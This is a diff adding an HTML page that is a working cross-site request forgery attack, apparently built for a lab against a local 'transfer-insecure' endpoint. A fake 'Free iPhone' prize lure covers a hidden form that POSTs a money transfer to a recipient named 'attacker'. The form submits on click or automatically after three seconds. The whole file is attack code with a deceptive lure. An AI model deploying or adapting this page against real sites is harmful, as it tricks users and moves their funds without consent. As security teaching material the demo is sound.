@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<body style="font-family: Arial; padding: 40px; text-align: center;">
+
+<h2 style="color: green;">🎉 Congratulations! You won a Free iPhone!</h2>
+<p>Click the button below to claim your prize.</p>
+
+<!-- Fake Prize Claim Button -->
+<button
+    onclick="submitAttack()"
+    style="
+        padding: 12px 20px;
+        font-size: 18px;
+        background-color: #28a745;
+        border: none;
+        color: white;
+        border-radius: 6px;
+        cursor: pointer;
+    ">
+    Claim Prize
+</button>
+
+<!-- Hidden CSRF Attack Form -->
+<form
+    action="http://127.0.0.1:8000/transfer-insecure/"
+    method="POST"
+    id="attackForm"
+    style="display:none;"
+>
+    <input type="hidden" name="recipient" value="attacker">
+    <input type="hidden" name="amount" value="50">
+</form>
+
+<script>
+    // Submit immediately when user clicks the button
+    function submitAttack() {
+        document.getElementById("attackForm").submit();
+    }
+
+    // Auto-trigger the attack after 3 seconds if user doesn't click
+    setTimeout(() => {
+        document.getElementById("attackForm").submit();
+    }, 3000);
+</script>
+
+</body>
+</html>
